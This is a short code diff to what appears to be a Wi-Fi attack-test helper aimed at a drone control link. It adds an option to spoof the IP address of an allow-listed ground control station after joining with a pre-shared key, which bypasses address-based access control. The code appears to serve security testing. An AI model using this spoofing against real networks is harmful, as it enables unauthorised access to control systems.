@@ -37,7 +37,8 @@ def leave() -> None:
     _x(f"ip addr flush dev {DEV}; ip link set {DEV} down; true")
 
 
-def join(psk: str = DEFAULT_PSK, timeout: float = 25) -> Dict:
+def join(psk: str = DEFAULT_PSK, timeout: float = 25, ip: str = IP) -> Dict:
+    """ip = GCS_WIFI_IP impersonates the allow-listed GCS on the Wi-Fi segment (member-address spoofing)"""
     leave()
     conf = f'ctrl_interface=/tmp/wpa_att\\nnetwork={{\\n ssid=\\"{SSID}\\"\\n psk=\\"{psk}\\"\\n scan_ssid=1\\n}}\\n'
     _x(f'printf "{conf}" > /tmp/wpa_att.conf')
@@ -51,7 +52,7 @@ def join(psk: str = DEFAULT_PSK, timeout: float = 25) -> Dict:
             break
         time.sleep(0.5)
     t_assoc = round(time.time() - t0, 2)
-    _x(f"ip addr add {IP}/24 dev {DEV} 2>/dev/null; true")
+    _x(f"ip addr add {ip}/24 dev {DEV} 2>/dev/null; true")
     ping = _x(f"ping -c 2 -W 1 -I {DEV} {CC_WIFI_IP}").stdout.count("bytes from")
     return {"associated": assoc, "t_assoc_s": t_assoc if assoc else None, "ping_replies": ping}
 
